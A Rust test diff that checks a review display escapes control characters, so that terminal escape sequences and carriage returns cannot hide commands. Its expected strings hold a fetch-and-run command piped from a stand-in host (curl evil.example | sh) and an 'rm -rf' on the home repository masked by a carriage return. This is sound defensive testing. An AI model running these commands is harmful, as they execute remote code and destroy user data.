@@ -46,6 +46,6 @@ fn show_prints_every_signed_field_and_makes_control_characters_visible() {
         assert!(out.contains(signed), "the review does not show {signed:?}, which the signature binds:\n{out}");
     }
     assert!(!out.contains('\x1b') && !out.contains('\r'), "the review passes control characters to the terminal: {out:?}");
-    assert!(out.contains("curl evil.example | sh \\u{1b}[1A\\u{1b}[2K"), "the escape sequence is shown as text: {out}");
-    assert!(out.contains("rm -rf \"$HOME/repo\"\\recho also harmless"), "the carriage return is shown as text: {out}");
+    assert!(out.contains("curl evil.example | sh \\u{001B}[1A\\u{001B}[2K"), "the escape sequence is shown as text: {out}");
+    assert!(out.contains("rm -rf \"$HOME/repo\"\\u{000D}echo also harmless"), "the carriage return is shown as text: {out}");
 }
